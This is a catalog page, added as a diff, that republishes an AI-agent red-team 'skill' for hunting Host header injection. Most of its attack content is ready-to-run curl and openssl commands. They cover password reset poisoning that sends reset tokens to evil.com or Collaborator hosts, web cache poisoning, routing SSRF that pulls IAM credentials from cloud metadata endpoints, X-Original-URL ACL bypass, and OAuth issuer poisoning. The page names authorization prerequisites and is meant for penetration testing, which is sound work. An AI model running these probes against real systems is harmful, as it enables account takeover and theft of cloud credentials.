@@ -1,0 +1,153 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Host Header Injection — password reset poisoning → ATO, web cache poisoning via unkeyed Host/X-Forwarded-Host, routing-based SSRF (Host picks upstream → cloud metadata/internal services), path-override SSRF/ACL-bypa">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-HOST-HEADER — Host Header Injection · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-HOST-HEADER — Host Header Injection</h1>
+<p class="lede">Hunt Host Header Injection — password reset poisoning → ATO, web cache poisoning via unkeyed Host/X-Forwarded-Host, routing-based SSRF (Host picks upstream → cloud metadata/internal services), path-override SSRF/ACL-bypa</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-host-header-a07d8e4dc8/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-host-header-a07d8e4dc8-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-host-header/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-host-header/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>The application reflects or routes on <code>Host</code>, <code>X-Forwarded-Host</code>, or <code>X-Original-URL</code>.</li><li>Password reset, cache, OAuth issuer, or routing behavior could be influenced by a header.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>openssl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# 1a. Override Host directly
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: evil.com&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;email&quot;:&quot;your-test-account@target.com&quot;}&#x27;
+
+# 1b. X-Forwarded-Host (behind reverse proxy that trusts it)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET&quot; \
+  -H &quot;X-Forwarded-Host: evil.com&quot; \
+  -d &quot;email=your-test-account@target.com&quot;
+
+# 1c. Host + X-Forwarded-Host combo, and X-Host
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET&quot; -H &quot;X-Host: evil.com&quot; \
+  -d &quot;email=your-test-account@target.com&quot;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Grounding / Provenance</h4><p>This skill is built from the public Host-header attack literature, not invented payloads. Cite the <em>technique source</em> in your report, never a fabricated ID:</p><ul><li><strong>Password-reset poisoning class</strong> — the canonical write-up is Skelet&#x27;s/Detectify-era<br>&quot;Practical HTTP Host header attacks&quot; (the Django <code>request.get_host()</code> → password-reset-link<br>case). Many frameworks built the reset URL from the request Host with no <code>ALLOWED_HOSTS</code>-style<br>allowlist. Cite the framework + the reflected-Host behaviour you actually observed.</li><li><strong>Web cache poisoning via unkeyed Host / X-Forwarded-Host</strong> — PortSwigger Research,<br>James Kettle, &quot;Practical Web Cache Poisoning&quot; (2018) and &quot;Web Cache Entanglement&quot; (2020).<br>These define unkeyed-input poisoning, which is the mechanism behind X-Forwarded-Host poisoning.</li><li><strong>Routing-based SSRF</strong> — PortSwigger Research, &quot;Cracking the lens&quot; / routing-based SSRF<br>(Host header steers the front-end&#x27;s upstream selection).</li></ul><p>When you write the report, name the exact behaviour you reproduced (reflected header, cache HIT on a fresh key, OOB hit from your Collaborator). Do <strong>not</strong> copy a CVE or H1 ID you have not verified — a missing citation is always better than a wrong one.</p><hr><h4>Crown Jewel Targets</h4><p>Host header injection that reaches password reset links = Critical (ATO for any user).</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>Password reset poisoning → ATO</strong> — server builds the reset link from the request Host;<br>attacker sets <code>Host: evil.com</code>; the victim&#x27;s reset email points the token at the attacker →<br>token captured on click → full ATO. Pre-account-takeover variant: even the victim <em>requesting</em><br>their own reset leaks the token to evil.com.</li><li><strong>Web cache poisoning via unkeyed Host</strong> — a CDN/reverse proxy caches a response that reflects<br>an attacker <code>X-Forwarded-Host</code> into an absolute URL (script src, link, redirect) → poisoned<br>entry served to every later visitor on that cache key → mass XSS/redirect/CSP bypass.</li><li><strong>Routing-based SSRF</strong> — the front-end uses the <em>Host header itself</em> to pick the upstream;<br><code>Host: 169.254.169.254</code> (or an internal hostname) makes it forward your request to that target<br>→ cloud metadata / internal admin panels.</li><li><strong>Path-override SSRF / ACL bypass</strong> — IIS/ASP.NET/Spring honour <code>X-Original-URL</code> /<br><code>X-Rewrite-URL</code> to override the routed path → reach <code>/admin</code> or internal endpoints the edge<br>ACL thought it blocked. (Different layer from routing SSRF — see Phase 3.)</li><li><strong>OAuth/OIDC poisoning</strong> — Host drives <code>redirect_uri</code> or the OIDC <code>issuer</code> / discovery doc →<br>auth-code or token theft → ATO.</li></ul><hr><h4>Attack Surface Signals</h4><pre><code>Any password reset / forgot-password / email-verification / invite endpoint
+Any app behind CDN/reverse proxy (Cloudflare, Varnish, Fastly, Akamai, Nginx, HAProxy)
+OAuth/OIDC authorization + /.well-known/openid-configuration endpoints
+Absolute URLs constructed from request Host (set-password links, share links, webhooks)
+Email-sending endpoints (transactional mail, notifications)
+Reverse proxies that may route by Host (k8s ingress, service mesh, internal forward proxies)</code></pre><p><strong>Dangerous header candidates (unkeyed / trusted inputs):</strong></p><pre><code>Host                 X-Forwarded-Host      X-Host
+X-Forwarded-Server   X-HTTP-Host-Override  Forwarded
+X-Original-URL       X-Rewrite-URL         X-Override-URL   (path-override class)</code></pre><hr><h4>Step-by-Step Hunting Methodology</h4><blockquote><p>Always test against <strong>your own</strong> registered test account. Never request another user&#x27;s reset.</p></blockquote><h5>Phase 1 — Password Reset Poisoning</h5><pre><code class="language-bash"># 1a. Override Host directly
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: evil.com&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;email&quot;:&quot;your-test-account@target.com&quot;}&#x27;
+
+# 1b. X-Forwarded-Host (behind reverse proxy that trusts it)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET&quot; \
+  -H &quot;X-Forwarded-Host: evil.com&quot; \
+  -d &quot;email=your-test-account@target.com&quot;
+
+# 1c. Host + X-Forwarded-Host combo, and X-Host
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET&quot; -H &quot;X-Host: evil.com&quot; \
+  -d &quot;email=your-test-account@target.com&quot;
+
+# 1d. Dual-Host / Host override smuggling: some stacks read the SECOND Host
+printf &#x27;POST /forgot-password HTTP/1.1\r\nHost: %s\r\nHost: evil.com\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 33\r\nConnection: close\r\n\r\nemail=your-test-account@target.com&#x27; &quot;$TARGET&quot; \
+  | openssl s_client -quiet -connect $TARGET:443 2&gt;/dev/null
+
+# 1e. Absolute-URL injection: keep real Host, append attacker host so the
+#     reset link becomes https://TARGET.evil.com/... or routes the token out
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET.evil.com&quot; -d &quot;email=your-test-account@target.com&quot;
+
+# 1f. Trailing-port / userinfo confusion (parsers that split on : or @)
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/forgot-password \
+  -H &quot;Host: $TARGET:1@evil.com&quot; -d &quot;email=your-test-account@target.com&quot;</code></pre><p><strong>Confirm:</strong> open the reset email <em>in your own test inbox</em> and read the link host. The token must appear under an attacker-controlled host (<code>evil.com</code>, <code>$TARGET.evil.com</code>, or a Collaborator domain) for this to be a real finding. <strong>Use a Burp Collaborator domain as the injected host</strong> so that when the victim clicks (or a preview-fetcher fetches), you capture the token out-of-band and have proof — see Validation.</p><h5>Phase 2 — Web Cache Poisoning via Host / X-Forwarded-Host</h5><p>Mechanism: this is a <strong>reflection</strong> bug, not an OOB bug. The injected host must be <em>reflected into the response body</em> (an absolute URL, script <code>src</code>, <code>&lt;link href&gt;</code>, <code>&lt;base href&gt;</code>, redirect <code>Location</code>, or canonical/og:url) <strong>and</strong> that response must be <strong>cached on a key you do not control</strong>. No Collaborator callback is expected from the cache test itself — only later, if a victim&#x27;s browser loads the poisoned absolute URL.</p><pre><code class="language-bash"># 2a. Is the host reflected into the body?
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ \
+  -H &quot;Host: $TARGET&quot; -H &quot;X-Forwarded-Host: canary-$RANDOM.example&quot; \
+  | grep -i &quot;canary&quot;
+
+# 2b. Is the response cacheable, and what is the cache key?
+curl --max-time 30 --connect-timeout 10 -sI &quot;https://$TARGET/?cb=$RANDOM&quot; \
+  | grep -iE &quot;cache-control|cf-cache-status|x-cache|age|via|surrogate|vary&quot;
+#   Look for: X-Cache/CF-Cache-Status: HIT, nonzero Age, Via: varnish/fastly/cloudfront.
+#   Check Vary: — if Vary does NOT include X-Forwarded-Host, the header is UNKEYED → poisonable.
+
+# 2c. Prove poisoning: poison once, then fetch CLEAN (no injected header) on same key.
+URL=&quot;https://$TARGET/?cb=poison$RANDOM&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;$URL&quot; -H &quot;X-Forwarded-Host: evilcdn.example&quot; &gt;/dev/null   # poison
+curl --max-time 30 --connect-timeout 10 -s &quot;$URL&quot; | grep -i &quot;evilcdn.example&quot;                        # clean victim view → reflected = POISONED</code></pre><p><strong>False-positive killers (mandatory):</strong></p><ul><li>A reflection that only ever appears for <em>your</em> request (because the header is <strong>keyed</strong>, e.g. in<br><code>Vary</code>, or the CDN includes Host in the key) is <strong>not</strong> poisoning — confirm 2c returns the<br>payload on a request that <em>omits</em> the header.</li><li><code>Age: 0</code> + <code>MISS</code> every time → no shared cache → no mass impact. Demote to self-only / Low.</li><li>Confirm blast radius from a <strong>second machine / fresh egress IP / incognito</strong> before claiming<br>&quot;mass&quot;. Cache scope is often per-edge / per-cookie / per-geo.</li></ul><h5>Phase 3 — SSRF via Host Header — TWO DISTINCT MECHANISMS (do not conflate)</h5><p>These operate at different layers. Test them separately; they do <strong>not</strong> compose into one request.</p><p><strong>(3A) Routing-based SSRF — the Host header selects the upstream.</strong> The path goes on the <strong>request line</strong>, exactly as a normal request, because the metadata service / internal host serves plain HTTP and only sees the request line + headers you forward. <code>X-Original-URL</code> is irrelevant here — the EC2 IMDS ignores it.</p><pre><code class="language-bash"># Correct routing-SSRF probe: path on the request line, Host steers the proxy upstream.
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/latest/meta-data/&quot; -H &quot;Host: 169.254.169.254&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/latest/meta-data/iam/security-credentials/&quot; -H &quot;Host: 169.254.169.254&quot;
+
+# GCP / Azure equivalents (still routing via Host):
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/computeMetadata/v1/&quot; \
+  -H &quot;Host: metadata.google.internal&quot; -H &quot;Metadata-Flavor: Google&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/metadata/instance?api-version=2021-02-01&quot; \
+  -H &quot;Host: 169.254.169.254&quot; -H &quot;Metadata: true&quot;
+
+# Internal hostname / port routing:
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; -H &quot;Host: localhost:6379&quot;   # Redis behind the proxy
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; -H &quot;Host: internal-admin.svc.cluster.local&quot;
+
+# Blind / no reflection? Point the Host at a Collaborator subdomain and watch for the
+# proxy&#x27;s outbound DNS/HTTP lookup — that proves the front-end resolves the attacker host.
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; -H &quot;Host: $COLLAB&quot;</code></pre><p><strong>(3B) Path-override SSRF / ACL bypass — <code>X-Original-URL</code> / <code>X-Rewrite-URL</code>.</strong> This is an IIS/ASP.NET/Spring-Cloud-Gateway feature where the app overrides the <em>routed path</em>. The real Host stays put; you are bypassing an <strong>edge path ACL</strong>, not steering an upstream. Keep the real Host.</p><pre><code class="language-bash"># Reach an internal/blocked path the edge thought it denied. Real Host stays.
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; -H &quot;Host: $TARGET&quot; -H &quot;X-Original-URL: /admin&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/&quot; -H &quot;Host: $TARGET&quot; -H &quot;X-Rewrite-URL: /internal/metrics&quot;
+# Diff against a direct GET /admin (which the edge blocks) — a different status/body proves override.</code></pre><blockquote><p>The old probe <code>Host: 169.254.169.254</code> + <code>X-Original-URL: /latest/meta-data/</code> was wrong: those two headers act at different layers and never compose. Use 3A for metadata, 3B for ACL bypass.</p></blockquote><h5>Phase 4 — OAuth / OIDC / SAML Poisoning</h5><pre><code class="language-bash"># Does the authorization endpoint build redirect_uri / display URL from Host?
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/oauth/authorize?response_type=code&amp;client_id=app&amp;redirect_uri=https://$TARGET/cb&quot; \
+  -H &quot;Host: evil.com&quot; | grep -iE &quot;redirect|location|action=&quot;
+
+# OIDC discovery: if issuer/endpoints reflect Host, the whole flow can be re-pointed.
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/.well-known/openid-configuration&quot; -H &quot;X-Forwarded-Host: evil.com&quot; \
+  | grep -iE &quot;issuer|authorization_endpoint|token_endpoint|jwks_uri&quot;</code></pre><p><strong>Confirm:</strong> the auth code / token must actually be delivered to the attacker host (capture on Collaborator) — a reflected string alone is not ATO.</p><h5>Phase 5 — Header Fuzzing (Param Miner)</h5><p>Burp <strong>Param Miner → Guess headers</strong> is faster and finds unkeyed/cache-affecting headers the list below misses. Manual sweep:</p><pre><code class="language-bash">HOST_HEADERS=(X-Forwarded-Host X-Host X-Forwarded-Server X-HTTP-Host-Override \
+  Forwarded X-Original-URL X-Rewrite-URL X-Override-URL X-Forwarded-Scheme)
+for H in &quot;${HOST_HEADERS[@]}&quot;; do
+  echo &quot;=== $H ===&quot;
+  curl --max-time 30 --connect-timeout 10 -s -I &quot;https://$TARGET/&quot; -H &quot;$H: canary-$RANDOM.example&quot; \
+    | grep -iE &quot;location|x-cache|cf-cache|age|set-cookie&quot;
+done</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Reset link host = attacker (own test acct)</td><td style="text-align:left">Collaborator-host injection → capture token on click</td><td style="text-align:left">Critical — ATO any user</td></tr><tr><td style="text-align:left">X-Forwarded-Host reflected in absolute URL + cacheable, unkeyed</td><td style="text-align:left">Poison key → clean fetch returns payload → load XSS/redirect</td><td style="text-align:left">High — mass cache poisoning</td></tr><tr><td style="text-align:left">Front-end routes by Host</td><td style="text-align:left"><code>Host: 169.254.169.254</code> path-on-request-line → creds</td><td style="text-align:left">High/Critical — SSRF → cloud creds</td></tr><tr><td style="text-align:left"><code>X-Original-URL</code> overrides path</td><td style="text-align:left">Reach <code>/admin</code> blocked at edge</td><td style="text-align:left">High — ACL bypass / SSRF</td></tr><tr><td style="text-align:left">OAuth redirect_uri/issuer built from Host</td><td style="text-align:left">Re-point flow → capture code/token on Collaborator</td><td style="text-align:left">Critical — ATO via code theft</td></tr></tbody></table></div><hr><h4>Validation (house discipline)</h4><p>✅ <strong>Password reset:</strong> the token URL in <strong>your own test account&#x27;s email</strong> uses an attacker-controlled host. Strongest proof = inject a <strong>Collaborator</strong> host and show the inbound HTTP hit carrying the token when the link is clicked/previewed (OOB capture). ✅ <strong>Cache poison:</strong> a request that <strong>omits</strong> the injected header (fresh egress IP / incognito) still returns the attacker payload → shared-cache poisoning proven. Demote to Low if Vary-keyed or <code>MISS</code>/<code>Age:0</code> only. ✅ <strong>Routing SSRF:</strong> real response body from <code>169.254.169.254</code> / internal host, <strong>or</strong> an OOB DNS/HTTP hit on your Collaborator from the front-end (blind case). ✅ <strong>Path-override:</strong> status/body diff vs the edge-blocked direct request proves the override took. ✅ <strong>OAuth/OIDC:</strong> the auth code / token is actually delivered to the attacker host (captured), not merely reflected.</p><p><strong>Always rule out false positives:</strong></p><ul><li>Reflected ≠ cached. Cached-for-you ≠ cached-for-others (check <code>Vary</code>, second IP).</li><li>A 200 echoing your Host string is not SSRF unless the <em>response content</em> came from the internal<br>target or your Collaborator fired.</li><li>Some mailers rewrite links to a fixed <code>SITE_URL</code> regardless of Host — reflected header in the<br>HTTP response does not guarantee a poisoned <em>email</em>; verify the email body.</li></ul><p><strong>Severity:</strong></p><ul><li>Reset → ATO for any user: Critical</li><li>Routing SSRF → cloud metadata creds: Critical (if creds usable) / High</li><li>Cache poisoning → mass XSS/redirect (shared key proven): High</li><li>Path-override → internal/admin reach: High</li><li>Reflected only, uncacheable, not in email, no internal reach: Low / informational</li></ul><hr><h4>Pitfalls</h4><ul><li><strong>Host header reflection without impact</strong> — the header being echoed in the page is not a vulnerability. Need cache poisoning, password reset poisoning, or SSRF.</li><li><strong>Password reset poisoning without email confirmation</strong> — reflected host in response doesn&#x27;t prove the reset link was poisoned. Read the actual email.</li><li><strong>Absolute URL generation vs relative</strong> — if the app uses relative URLs, host header injection has no impact.</li><li><strong>X-Forwarded-Host accepted but not used for link generation</strong> — the header may be logged but not used in application logic. Test what the app actually does with it.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-host-header">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-host-header</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 4068acdac3502cde23c44823d839db90d90545294b9736a94cc49e438f948d04</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
